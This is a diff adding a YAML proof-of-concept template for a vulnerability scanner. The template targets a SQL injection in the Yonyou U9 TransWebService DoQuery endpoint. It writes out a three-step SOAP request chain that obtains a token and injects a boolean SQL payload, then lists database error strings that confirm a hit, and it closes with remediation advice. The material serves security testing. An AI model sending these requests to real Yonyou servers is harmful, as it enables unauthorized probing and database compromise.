@@ -1,0 +1,146 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1988
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /CS/Office/TransWebService.asmx
+    Headers: |-
+      Cookie: .ASPXANONYMOUS=1trTf5ff2gEkAAAAMzU0N2I3ZjctYzg0OC00YWFmLTliZTEtNDI2NDc1YmYyMTc10; ASP.NET_SessionId=ntvjalpizrae22kebxy5tn0g
+      Priority: u=1
+      SOAPAction: [http://tempuri.org/GetEnterprise](http://tempuri.org/GetEnterprise)
+      Content-Type: text/xml;charset=UTF-8
+    PostData: |-
+      <soap:Envelope xmlns:soap="http://www.w3.org/2003/05/soap-envelope" xmlns:tem="http://tempuri.org/">
+      <soap:Header/>
+      <soap:Body>
+      <tem:GetEnterprise/>
+      </soap:Body>
+      </soap:Envelope>
+
+      步骤2：获取token
+      POST /CS/Office/TransWebService.asmx HTTP/1.1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/117.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate, br
+      Connection: close
+      Cookie: .ASPXANONYMOUS=1trTf5ff2gEkAAAAMzU0N2I3ZjctYzg0OC00YWFmLTliZTEtNDI2NDc1YmYyMTc10; ASP.NET_SessionId=ntvjalpizrae22kebxy5tn0g
+      Upgrade-Insecure-Requests: 1
+      Priority: u=1
+      SOAPAction: [http://tempuri.org/GetToken](http://tempuri.org/GetToken)
+      Content-Type: text/xml;charset=UTF-8
+      Host:
+      Content-Length: 274
+
+      <soap:Envelope xmlns:soap="http://www.w3.org/2003/05/soap-envelope" xmlns:tem="http://tempuri.org/">
+      <soap:Header/>
+      <soap:Body>
+      <tem:GetToken>
+      <!--type: string-->
+      <tem:endId>800</tem:endId>
+      </tem:GetToken>
+      </soap:Body>
+      </soap:Envelope>
+
+      步骤3：插入SQL语句验证漏洞
+      POST /CS/Office/TransWebService.asmx HTTP/1.1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/117.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate, br
+      Connection: close
+      Cookie: .ASPXANONYMOUS=1trTf5ff2gEkAAAAMzU0N2I3ZjctYzg0OC00YWFmLTliZTEtNDI2NDc1YmYyMTc10; ASP.NET_SessionId=ntvjalpizrae22kebxy5tn0g
+      Upgrade-Insecure-Requests: 1
+      Priority: u=1
+      SOAPAction: [http://tempuri.org/DoQuery](http://tempuri.org/DoQuery)
+      Content-Type: text/xml;charset=UTF-8
+      Host:
+      Content-Length: 457
+
+      <soap:Envelope xmlns:soap="http://www.w3.org/2003/05/soap-envelope" xmlns:tem="http://tempuri.org/">
+      <soap:Header/>
+      <soap:Body>
+      <tem:DoQuery>
+      <!--type: string-->
+      <tem:token>Kp6iL9otgGlgsewf7WNyyT+BCVbWriP4</tem:token>
+      <!--type: string-->
+      <tem:command>
+      (SELECT CONCAT(CONCAT('qzzjq',(CASE WHEN (7696=7696) THEN '1' ELSE '0' END)),'qxbqq'))
+      </tem:command>
+      </tem:DoQuery>
+      </soap:Body>
+      </soap:Envelope>
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友U9 DoQuery SQL注入漏洞
+    Description: |-
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: body="logo-u9.png"
+  en:
+    Name: Yonyou SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Yonyou
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
